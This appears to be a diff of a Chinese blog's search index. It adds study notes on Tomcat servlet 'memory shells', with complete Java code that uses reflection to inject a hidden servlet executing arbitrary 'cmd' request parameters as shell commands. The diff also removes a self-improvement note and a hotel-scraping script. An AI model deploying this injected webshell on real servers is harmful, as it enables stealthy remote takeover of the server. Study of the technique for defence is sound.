-<p><a href="https://www.jianshu.com/p/ed74f6e1cbdb">参考连接</a></p>
-]]></content>
-      <categories>
-        <category>网络安全</category>
-      </categories>
-      <tags>
-        <tag>severlet内存马</tag>
       </tags>
   </entry>
   <entry>
@@ -1171,6 +1117,60 @@
       </tags>
   </entry>
   <entry>
+    <title>内存马学习笔记（二）</title>
+    <url>/2024/03/17/%E5%86%85%E5%AD%98%E9%A9%AC%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0%EF%BC%88%E4%BA%8C%EF%BC%89/</url>
+    <content><![CDATA[<h1 id="内存马学习笔记（二）"><a href="#内存马学习笔记（二）" class="headerlink" title="内存马学习笔记（二）"></a>内存马学习笔记（二）</h1><h2 id="severlet内存马"><a href="#severlet内存马" class="headerlink" title="severlet内存马"></a>severlet内存马</h2><p>还是那两句话</p>
+<p> Servlet、Listener、Filter 由 <code>javax.servlet.ServletContext</code> 去加载 </p>
+<p> Servlet 3.0 API 允许使 ServletContext 用动态进行注册 </p>
+<h3 id="先分析流程"><a href="#先分析流程" class="headerlink" title="先分析流程"></a>先分析流程</h3><p>createstandard  context&#x3D;StandardEngine[Catalina].StandardHost[localhost].StandardContext[&#x2F;tomcat_war]</p>
+<blockquote>
+<p>catalina 就是Tomcat服务器使用的 Apache实现的servlet容器的 名字。</p>
+<p>Tomcat的核心分为3个部分: </p>
+<p>（1）Web容器—处理静态页面； （2）catalina — 一个servlet容器—–处理servlet; （3）还有就是JSP容器，它就是把jsp页面翻译成一般的servlet。</p>
+</blockquote>
+<blockquote>
+<p>对于tomcat的目录来说，<code>webapps目录</code>对应的就是 <code>Host</code> 组件，下面的 <code>cas</code> 和 <code>manager</code> 等一个个webapp对应的就是 <code>Context</code> 组件，Wrapper 就是容器内的 Servlet了</p>
+</blockquote>
+<p>接着根据hostconfig类manageapp方法，通过 addchild，把Wrapper 装载到severlet</p>
+<p>然后就是child.start(),然后一系列filter就进入了service方法</p>
+<blockquote>
+<p>在servelet装载前  org.apache.catalina.core.StandardContext#startInternal()中表明了Tomcat启动加载的顺序：Listener -&gt; Filter -&gt; Servlet </p>
+<p>同时也要注意这里的<code> loadOnStartup</code>,对于他我们需要满足一些条件</p>
+</blockquote>
+<h3 id="写exp"><a href="#写exp" class="headerlink" title="写exp"></a>写exp</h3><p>先创立一个恶意的servlet</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="type">Servlet</span> <span class="variable">servlet</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Servlet</span>() &#123;</span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">init</span><span class="params">(ServletConfig config)</span> <span class="keyword">throws</span> ServletException &#123;</span><br><span class="line"></span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> ServletConfig <span class="title function_">getServletConfig</span><span class="params">()</span> &#123;</span><br><span class="line">                <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">service</span><span class="params">(ServletRequest req, ServletResponse res)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">                <span class="type">String</span> <span class="variable">cmd</span> <span class="operator">=</span> req.getParameter(<span class="string">&quot;cmd&quot;</span>);</span><br><span class="line">                <span class="type">boolean</span> isLinux=<span class="literal">true</span>;</span><br><span class="line">                <span class="type">String</span> <span class="variable">property</span> <span class="operator">=</span> System.getProperty(<span class="string">&quot;os.name&quot;</span>);</span><br><span class="line">                <span class="comment">//获取当前操作系统的名字，property财产，所有物</span></span><br><span class="line">                <span class="keyword">if</span>(property!=<span class="literal">null</span>&amp;&amp;property.toLowerCase().contains(<span class="string">&quot;win&quot;</span>))&#123;</span><br><span class="line">                    isLinux=<span class="literal">false</span>;</span><br><span class="line">                &#125;</span><br><span class="line">                String[] cmds = isLinux ? <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;bin/sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, cmd&#125; : <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;cmd.exe&quot;</span>, <span class="string">&quot;/c&quot;</span>, cmd&#125;;</span><br><span class="line">                <span class="comment">//利用“bin/sh”下的解释器，参数是 -c，表示后面的参数将已命名执行，执行的命令是ps -ef | grep java，查看所有进程，利用管道符把结果传给右边</span></span><br><span class="line">                <span class="type">InputStream</span> <span class="variable">inputStream</span> <span class="operator">=</span> Runtime.getRuntime().exec(cmds).getInputStream();</span><br><span class="line">                <span class="comment">//getinputstream()用来读取输出结果</span></span><br><span class="line">                <span class="type">Scanner</span> <span class="variable">scanner</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Scanner</span>(inputStream).useDelimiter(<span class="string">&quot;\\a&quot;</span>);</span><br><span class="line">                <span class="type">String</span> <span class="variable">s</span> <span class="operator">=</span> scanner.hasNext() ? scanner.next() : <span class="string">&quot;&quot;</span>;</span><br><span class="line">                <span class="type">PrintWriter</span> <span class="variable">writer</span> <span class="operator">=</span> res.getWriter();</span><br><span class="line">                writer.println(s);</span><br><span class="line">                writer.flush();</span><br><span class="line">                writer.close();</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> String <span class="title function_">getServletInfo</span><span class="params">()</span> &#123;</span><br><span class="line">                <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">            &#125;</span><br><span class="line"></span><br><span class="line">            <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">destroy</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">            &#125;</span><br><span class="line">        &#125;;</span><br></pre></td></tr></table></figure>
+
+<p>servletcontext#addservlet被ApplicationContextFacade调用，根本是在ApplicationContext类实现</p>
+<blockquote>
+<p>addservlet:</p>
+<p>根据servletName获取wrapper，（这里的createwrapper是调用的standardcontext里的方法）通过addchild添加到context里面，并添加一些信息，返回ApplicationServletRegistration</p>
+</blockquote>
+<p>可以通过如下代码实现：</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="type">StandardContext</span> <span class="variable">servletContext</span> <span class="operator">=</span> (StandardContext)req.getSession().getServletContext();</span><br><span class="line">     <span class="type">Wrapper</span> <span class="variable">mywrapper</span> <span class="operator">=</span> servletContext.createWrapper();</span><br><span class="line">     mywrapper.setName(<span class="string">&quot;mywapper&quot;</span>);</span><br><span class="line">     mywrapper.setServletClass(servletContext.getClass().getName());</span><br><span class="line">     mywrapper.setLoadOnStartup(<span class="number">1</span>);</span><br><span class="line">     <span class="comment">// 设置为1才会将Servlet添加至容器</span></span><br><span class="line">     <span class="comment">// 当值为0或者大于0时，表示容器在应用启动时就加载这个servlet；读取 web.xml中的每个Servlet 或者新建Servlet 默认是 -1</span></span><br><span class="line">     mywrapper.setServlet((Servlet) servletContext);</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>正常时wrapper装载到context,而我们是把当前context装载到<font color='red'>mywrapper</font></p>
+</blockquote>
+<p>但是现在的wrapper并不在  StandardContext 的 children 里面，可以通过 <code>StandardContext#addChild</code> 把它加到 StandardContext 的 children 当中。</p>
+<blockquote>
+<p>addchild中除了把wrapper添加进去,还进行了遍历,添加<code>servletMappings</code></p>
+</blockquote>
+<p>可以通过如下代码实现:</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line">servletContext.addChild(myWrapper);</span><br><span class="line">servletContext.addServletMapping(<span class="string">&quot;/testservlet&quot;</span>,<span class="string">&quot;mywapper&quot;</span>);</span><br></pre></td></tr></table></figure>
+
+<p>最终版本:</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> org.apache.catalina.Wrapper;</span><br><span class="line"><span class="keyword">import</span> org.apache.catalina.core.ApplicationContext;</span><br><span class="line"><span class="keyword">import</span> org.apache.catalina.core.StandardContext;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.*;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.annotation.WebServlet;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServlet;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServletRequest;</span><br><span class="line"><span class="keyword">import</span> javax.servlet.http.HttpServletResponse;</span><br><span class="line"><span class="keyword">import</span> java.io.IOException;</span><br><span class="line"><span class="keyword">import</span> java.io.InputStream;</span><br><span class="line"><span class="keyword">import</span> java.io.PrintWriter;</span><br><span class="line"><span class="keyword">import</span> java.lang.reflect.Field;</span><br><span class="line"><span class="keyword">import</span> java.util.Scanner;</span><br><span class="line"></span><br><span class="line"><span class="meta">@WebServlet(&quot;/*&quot;)</span></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">evilservlet</span> <span class="keyword">extends</span> <span class="title class_">HttpServlet</span> &#123;</span><br><span class="line">    <span class="meta">@Override</span></span><br><span class="line">    <span class="keyword">protected</span> <span class="keyword">void</span> <span class="title function_">doGet</span><span class="params">(HttpServletRequest req, HttpServletResponse resp)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">        <span class="keyword">try</span>&#123;</span><br><span class="line">            <span class="type">String</span> <span class="variable">urlPattern</span> <span class="operator">=</span> <span class="string">&quot;/hello&quot;</span>;</span><br><span class="line">            <span class="comment">//String urlPattern = &quot;*&quot;;</span></span><br><span class="line">            <span class="type">String</span> <span class="variable">servletName</span> <span class="operator">=</span> <span class="string">&quot;hello&quot;</span>;</span><br><span class="line">            <span class="comment">// 从 request 中获取 servletContext</span></span><br><span class="line">            <span class="type">ServletContext</span> <span class="variable">servletContext</span> <span class="operator">=</span> req.getSession().getServletContext();</span><br><span class="line">            <span class="comment">// 如果已有此 servletName 的 Servlet，则不再重复添加</span></span><br><span class="line">            <span class="keyword">if</span>(servletContext.getServletRegistration(servletName) == <span class="literal">null</span>) &#123;</span><br><span class="line">                <span class="type">Field</span> <span class="variable">servletfield</span> <span class="operator">=</span> servletContext.getClass().getDeclaredField(<span class="string">&quot;context&quot;</span>);</span><br><span class="line">                servletfield.setAccessible(<span class="literal">true</span>);</span><br><span class="line">                <span class="type">ApplicationContext</span> <span class="variable">applicationContext</span> <span class="operator">=</span> (ApplicationContext) servletfield.get(servletContext);</span><br><span class="line"></span><br><span class="line">                <span class="type">Field</span> <span class="variable">contextfield</span> <span class="operator">=</span> applicationContext.getClass().getDeclaredField(<span class="string">&quot;context&quot;</span>);</span><br><span class="line">                contextfield.setAccessible(<span class="literal">true</span>);</span><br><span class="line">                <span class="type">StandardContext</span> <span class="variable">standardContext</span> <span class="operator">=</span> (StandardContext) contextfield.get(applicationContext);</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">                <span class="comment">//新建servlet</span></span><br><span class="line">                <span class="type">Servlet</span> <span class="variable">servlet</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Servlet</span>() &#123;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">init</span><span class="params">(ServletConfig servletConfig)</span> <span class="keyword">throws</span> ServletException &#123;</span><br><span class="line"></span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> ServletConfig <span class="title function_">getServletConfig</span><span class="params">()</span> &#123;</span><br><span class="line">                        <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">service</span><span class="params">(ServletRequest servletRequest, ServletResponse servletResponse)</span> <span class="keyword">throws</span> ServletException, IOException &#123;</span><br><span class="line">                        <span class="type">String</span> <span class="variable">cmd</span> <span class="operator">=</span> servletRequest.getParameter(<span class="string">&quot;cmd&quot;</span>);</span><br><span class="line">                        <span class="type">boolean</span> <span class="variable">isLinux</span> <span class="operator">=</span> <span class="literal">true</span>;</span><br><span class="line">                        <span class="type">String</span> <span class="variable">osTyp</span> <span class="operator">=</span> System.getProperty(<span class="string">&quot;os.name&quot;</span>);</span><br><span class="line">                        <span class="keyword">if</span> (osTyp != <span class="literal">null</span> &amp;&amp; osTyp.toLowerCase().contains(<span class="string">&quot;win&quot;</span>)) &#123;</span><br><span class="line">                            isLinux = <span class="literal">false</span>;</span><br><span class="line">                        &#125;</span><br><span class="line">                        String[] cmds = isLinux ? <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;sh&quot;</span>, <span class="string">&quot;-c&quot;</span>, cmd&#125; : <span class="keyword">new</span> <span class="title class_">String</span>[]&#123;<span class="string">&quot;cmd.exe&quot;</span>, <span class="string">&quot;/c&quot;</span>, cmd&#125;;</span><br><span class="line">                        <span class="type">InputStream</span> <span class="variable">in</span> <span class="operator">=</span> Runtime.getRuntime().exec(cmds).getInputStream();</span><br><span class="line">                        <span class="type">Scanner</span> <span class="variable">s</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">Scanner</span>(in).useDelimiter(<span class="string">&quot;\\a&quot;</span>);</span><br><span class="line">                        <span class="type">String</span> <span class="variable">output</span> <span class="operator">=</span> s.hasNext() ? s.next() : <span class="string">&quot;&quot;</span>;</span><br><span class="line">                        <span class="type">PrintWriter</span> <span class="variable">out</span> <span class="operator">=</span> servletResponse.getWriter();</span><br><span class="line">                        out.println(output);</span><br><span class="line">                        out.flush();</span><br><span class="line">                        out.close();</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> String <span class="title function_">getServletInfo</span><span class="params">()</span> &#123;</span><br><span class="line">                        <span class="keyword">return</span> <span class="literal">null</span>;</span><br><span class="line">                    &#125;</span><br><span class="line">                    <span class="keyword">public</span> <span class="keyword">void</span> <span class="title function_">destroy</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">                    &#125;</span><br><span class="line">                &#125;;</span><br><span class="line"></span><br><span class="line">                <span class="comment">// 使用 Wrapper 封装 Servlet</span></span><br><span class="line">                <span class="type">Wrapper</span> <span class="variable">wrapper</span> <span class="operator">=</span> standardContext.createWrapper();</span><br><span class="line">                wrapper.setLoadOnStartup(<span class="number">1</span>);</span><br><span class="line">                wrapper.setName(servletName);</span><br><span class="line">                wrapper.setServlet(servlet);</span><br><span class="line">                wrapper.setServletClass(servlet.getClass().getName());</span><br><span class="line">                <span class="comment">// 向 children 中添加 wrapper</span></span><br><span class="line">                standardContext.addChild(wrapper);</span><br><span class="line">                <span class="comment">// 添加 servletMappings</span></span><br><span class="line">                standardContext.addServletMapping(urlPattern, servletName);</span><br><span class="line">                <span class="type">PrintWriter</span> <span class="variable">writer</span> <span class="operator">=</span> resp.getWriter();</span><br><span class="line">                writer.println(<span class="string">&quot;inject success !&quot;</span>);</span><br><span class="line">            &#125;</span><br><span class="line">        &#125;<span class="keyword">catch</span> (Exception e)&#123;</span><br><span class="line">            e.printStackTrace();</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p><a href="https://www.jianshu.com/p/ed74f6e1cbdb">参考连接</a></p>
+]]></content>
+      <categories>
+        <category>网络安全</category>
+      </categories>
+      <tags>
+        <tag>severlet内存马</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>《如何成为学习高手》读书感悟分享</title>
     <url>/2026/12/14/%E5%A6%82%E4%BD%95%E6%88%90%E4%B8%BA%E5%AD%A6%E4%B9%A0%E9%AB%98%E6%89%8B%E8%AF%BB%E4%B9%A6%E6%84%9F%E6%82%9F%E5%88%86%E4%BA%AB/</url>
     <content><![CDATA[<h1 id="《如何成为学习高手》读书感悟分享"><a href="#《如何成为学习高手》读书感悟分享" class="headerlink" title="《如何成为学习高手》读书感悟分享"></a>《如何成为学习高手》读书感悟分享</h1><h2 id="一、一句话概括"><a href="#一、一句话概括" class="headerlink" title="一、一句话概括"></a>一、一句话概括</h2><p>这是一期基于《如何成为学习高手》一书的个人感悟分享：以”<strong>成果 &#x3D; 效率 × 时间</strong>“为总纲，用<strong>费曼学习法</strong>解决效率问题，用<strong>忍耐枯燥的能力</strong>解决时间投入问题，并进一步指出”知道”与”做到”之间的鸿沟，以及身体素质作为人生长跑基础条件的意义。</p>
@@ -1256,136 +1256,6 @@
       </categories>
       <tags>
         <tag>学习方法</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>强化大脑</title>
-    <url>/2026/12/10/%E5%BC%BA%E5%8C%96%E5%A4%A7%E8%84%91/</url>
-    <content><![CDATA[<h1 id="强化大脑"><a href="#强化大脑" class="headerlink" title="强化大脑"></a>强化大脑</h1><h2 id="一、认知训练（输入端）"><a href="#一、认知训练（输入端）" class="headerlink" title="一、认知训练（输入端）"></a>一、认知训练（输入端）</h2><ul>
-<li>核心链路：<strong>接触新刺激 → 深度思考 → 复盘输出</strong>（考研学习）</li>
-</ul>
-<h2 id="二、身体基础"><a href="#二、身体基础" class="headerlink" title="二、身体基础"></a>二、身体基础</h2><h2 id="三、思维习惯（处理端）"><a href="#三、思维习惯（处理端）" class="headerlink" title="三、思维习惯（处理端）"></a>三、思维习惯（处理端）</h2><ul>
-<li><strong>沟通框架</strong>：了解对方情况 → 明确自己的目标 → 引导对方表达，采用「先 yes 后 but」的沟通策略</li>
-<li><strong>复杂问题处理</strong>：依托可复用的思维框架，而非临时应对</li>
-</ul>
-<h2 id="四、核心原则（理念层）"><a href="#四、核心原则（理念层）" class="headerlink" title="四、核心原则（理念层）"></a>四、核心原则（理念层）</h2><ol>
-<li><strong>直觉的养成条件</strong>：只有经过充分学习 + 反复练习，才能让「系统 1」（直觉思维）可靠地发挥作用</li>
-<li><strong>动态平衡观</strong>：事物之间不存在孤立关系，需动态处理以达成平衡结果</li>
-<li><strong>决策</strong>：长远的目光</li>
-</ol>
-<h2 id="五、复盘，辅助"><a href="#五、复盘，辅助" class="headerlink" title="五、复盘，辅助"></a>五、复盘，辅助</h2><ul>
-<li>每日复盘—— 书面笔记</li>
-<li>每日数字记录 —— 书面笔记</li>
-<li>书面思考 —— 「内存配合读写磁盘」</li>
-<li>定期总结归纳 —— 电子笔记</li>
-</ul>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>认知训练</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>携程酒店数据爬虫笔记</title>
-    <url>/2025/07/11/%E6%90%BA%E7%A8%8B%E9%85%92%E5%BA%97%E6%95%B0%E6%8D%AE%E7%88%AC%E8%99%AB/</url>
-    <content><![CDATA[<h1 id="携程酒店数据爬虫笔记（附源码）"><a href="#携程酒店数据爬虫笔记（附源码）" class="headerlink" title="携程酒店数据爬虫笔记（附源码）"></a>携程酒店数据爬虫笔记（附源码）</h1><h2 id="项目概述"><a href="#项目概述" class="headerlink" title="项目概述"></a>项目概述</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line">dp = ChromiumPage() <span class="comment"># 启动无头浏览器</span></span><br><span class="line"></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>) <span class="comment"># 监听指定API请求</span></span><br></pre></td></tr></table></figure>
-
-
-
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">packet = dp.listen.wait() <span class="comment"># 等待目标API响应</span></span><br><span class="line"></span><br><span class="line">json_data = packet.response.body <span class="comment"># 获取原始JSON</span></span><br><span class="line"></span><br><span class="line">hotel_list_data = json_data[<span class="string">&#x27;data&#x27;</span>][<span class="string">&#x27;hotelList&#x27;</span>] <span class="comment"># 提取酒店列表</span></span><br></pre></td></tr></table></figure>
-
-<p>代码：</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> DrissionPage._pages.chromium_page <span class="keyword">import</span> ChromiumPage</span><br><span class="line"></span><br><span class="line">f = <span class="built_in">open</span>(<span class="string">&#x27;../database/data4.csv&#x27;</span>, mode=<span class="string">&#x27;w&#x27;</span>, encoding=<span class="string">&#x27;utf-8&#x27;</span>, newline=<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">csv_writer = csv.DictWriter(f, fieldnames=[</span><br><span class="line">    <span class="string">&#x27;酒店&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;酒店图片&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;房间类型&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评论&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;价格&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;区域&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评分&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评价&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;环境&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;卫生&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;服务&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;设施&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;标签&#x27;</span>,</span><br><span class="line">])</span><br><span class="line">csv_writer.writeheader()</span><br><span class="line"><span class="comment"># 打开浏览器</span></span><br><span class="line">dp = ChromiumPage()</span><br><span class="line"><span class="comment"># 监听数据包</span></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>)</span><br><span class="line"><span class="comment"># 访问网站</span></span><br><span class="line">dp.get(<span class="string">&#x27;https://hotels.ctrip.com/hotels/list?countryId=1&amp;city=159&amp;provinceId=0&amp;checkin=2025/07/10&amp;checkout=2025/07/17&amp;optionId=159&amp;optionType=City&amp;directSearch=0&amp;display=%E5%90%89%E6%9E%97%E5%B8%82&amp;crn=1&amp;adult=2&amp;children=0&amp;searchBoxArg=t&amp;travelPurpose=0&amp;ctm_ref=ix_sb_dl&amp;domestic=1&amp;&amp;highPrice=400&amp;barCurr=CNY&amp;hotPoi=50%7C50%7C55502325&amp;sort=9&amp;lowPrice=300&amp;priceQuickFilters=4&#x27;</span>)</span><br><span class="line">    <span class="comment"># 等待并获取数据包</span></span><br><span class="line">packet = dp.listen.wait()</span><br><span class="line"><span class="comment"># 获取JSON数据</span></span><br><span class="line">json_data = packet.response.body</span><br><span class="line"><span class="comment"># 提取酒店列表</span></span><br><span class="line">hotel_list_data = json_data[<span class="string">&#x27;data&#x27;</span>][<span class="string">&#x27;hotelList&#x27;</span>]</span><br><span class="line"></span><br><span class="line">hotel_list = []</span><br><span class="line"></span><br><span class="line"><span class="comment"># 遍历每个酒店数据</span></span><br><span class="line"><span class="keyword">for</span> hotel_data <span class="keyword">in</span> hotel_list_data:</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        <span class="comment"># 获取酒店信息块</span></span><br><span class="line">        hotel_info = hotel_data[<span class="string">&#x27;hotelInfo&#x27;</span>]</span><br><span class="line">        position_info = hotel_info[<span class="string">&#x27;positionInfo&#x27;</span>]</span><br><span class="line">        comment_info = hotel_info.get(<span class="string">&#x27;commentInfo&#x27;</span>, &#123;&#125;)</span><br><span class="line"></span><br><span class="line">        room_type = <span class="string">&quot;未知&quot;</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理房间信息（取第一个房型）</span></span><br><span class="line">        room_info = &#123;&#125;</span><br><span class="line">        <span class="keyword">if</span> hotel_data.get(<span class="string">&#x27;roomInfo&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(hotel_data[<span class="string">&#x27;roomInfo&#x27;</span>]) &gt; <span class="number">0</span>:</span><br><span class="line">            room_info = hotel_data[<span class="string">&#x27;roomInfo&#x27;</span>][<span class="number">0</span>]</span><br><span class="line">            room_summary = room_info.get(<span class="string">&#x27;summary&#x27;</span>, &#123;&#125;)</span><br><span class="line">            room_type = room_summary.get(<span class="string">&#x27;saleRoomName&#x27;</span>, <span class="string">&#x27;未知&#x27;</span>)</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理用户评论</span></span><br><span class="line">        comment_title = <span class="string">&quot;&quot;</span></span><br><span class="line">        <span class="keyword">if</span> comment_info.get(<span class="string">&#x27;oneSentenceComment&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(comment_info[<span class="string">&#x27;oneSentenceComment&#x27;</span>]) &gt; <span class="number">0</span>:</span><br><span class="line">            comment_title = comment_info[<span class="string">&#x27;oneSentenceComment&#x27;</span>][<span class="number">0</span>].get(<span class="string">&#x27;tagTitle&#x27;</span>, <span class="string">&#x27;&#x27;</span>)</span><br><span class="line">        hotel_id = hotel_info[<span class="string">&#x27;summary&#x27;</span>][<span class="string">&#x27;hotelId&#x27;</span>]</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 提取酒店图片</span></span><br><span class="line">        image_urls = []</span><br><span class="line">        <span class="keyword">if</span> <span class="string">&#x27;hotelImages&#x27;</span> <span class="keyword">in</span> hotel_info <span class="keyword">and</span> <span class="string">&#x27;multiImgs&#x27;</span> <span class="keyword">in</span> hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>]:</span><br><span class="line">            <span class="keyword">for</span> img <span class="keyword">in</span> hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>][<span class="string">&#x27;multiImgs&#x27;</span>]:</span><br><span class="line">                image_urls.append(img[<span class="string">&#x27;url&#x27;</span>])</span><br><span class="line">        <span class="comment"># 拼接图片为逗号分隔的字符串</span></span><br><span class="line">        image_str = <span class="string">&quot;, &quot;</span>.join(image_urls)</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理各分项评分</span></span><br><span class="line">        sub_scores = comment_info.get(<span class="string">&#x27;subScore&#x27;</span>, [])</span><br><span class="line">        environment = sub_scores[<span class="number">0</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">0</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        health = sub_scores[<span class="number">1</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">1</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        service = sub_scores[<span class="number">2</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">2</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        facilities = sub_scores[<span class="number">3</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">3</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 收集标签</span></span><br><span class="line">        tag_list = []</span><br><span class="line">        <span class="keyword">for</span> room <span class="keyword">in</span> hotel_data.get(<span class="string">&#x27;roomInfo&#x27;</span>, []):</span><br><span class="line">            <span class="keyword">for</span> tag_type <span class="keyword">in</span> [<span class="string">&#x27;advantageTags&#x27;</span>, <span class="string">&#x27;promotionTags&#x27;</span>, <span class="string">&#x27;discountTags&#x27;</span>]:</span><br><span class="line">                <span class="keyword">if</span> room.get(<span class="string">&#x27;roomTags&#x27;</span>) <span class="keyword">and</span> tag_type <span class="keyword">in</span> room[<span class="string">&#x27;roomTags&#x27;</span>]:</span><br><span class="line">                    <span class="keyword">for</span> tag <span class="keyword">in</span> room[<span class="string">&#x27;roomTags&#x27;</span>][tag_type]:</span><br><span class="line">                        tag_list.append(tag.get(<span class="string">&#x27;tagTitle&#x27;</span>, <span class="string">&#x27;&#x27;</span>))</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 构建数据字典</span></span><br><span class="line">        dit = &#123;</span><br><span class="line">            <span class="string">&#x27;酒店&#x27;</span>: hotel_info[<span class="string">&#x27;nameInfo&#x27;</span>][<span class="string">&#x27;name&#x27;</span>],</span><br><span class="line">            <span class="string">&#x27;酒店图片&#x27;</span>:hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>][<span class="string">&#x27;multiImgs&#x27;</span>][<span class="number">0</span>][<span class="string">&#x27;url&#x27;</span>],</span><br><span class="line">            <span class="string">&#x27;房间类型&#x27;</span>:room_type,</span><br><span class="line">            <span class="string">&#x27;评论&#x27;</span>: comment_title,</span><br><span class="line">            <span class="string">&#x27;价格&#x27;</span>: room_info.get(<span class="string">&#x27;priceInfo&#x27;</span>, &#123;&#125;).get(<span class="string">&#x27;price&#x27;</span>, <span class="string">&#x27;无&#x27;</span>) <span class="keyword">if</span> room_info <span class="keyword">else</span> <span class="string">&#x27;无&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;区域&#x27;</span>: position_info[<span class="string">&#x27;zoneNames&#x27;</span>][<span class="number">0</span>] <span class="keyword">if</span> position_info.get(<span class="string">&#x27;zoneNames&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(</span><br><span class="line">                position_info[<span class="string">&#x27;zoneNames&#x27;</span>]) &gt; <span class="number">0</span> <span class="keyword">else</span> <span class="string">&#x27;无&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;评分&#x27;</span>: comment_info.get(<span class="string">&#x27;commentScore&#x27;</span>, <span class="string">&#x27;无&#x27;</span>),</span><br><span class="line">            <span class="string">&#x27;评价&#x27;</span>: comment_info.get(<span class="string">&#x27;commentDescription&#x27;</span>, <span class="string">&#x27;无&#x27;</span>),</span><br><span class="line">            <span class="string">&#x27;环境&#x27;</span>: environment,</span><br><span class="line">            <span class="string">&#x27;卫生&#x27;</span>: health,</span><br><span class="line">            <span class="string">&#x27;服务&#x27;</span>: service,</span><br><span class="line">            <span class="string">&#x27;设施&#x27;</span>: facilities,</span><br><span class="line">            <span 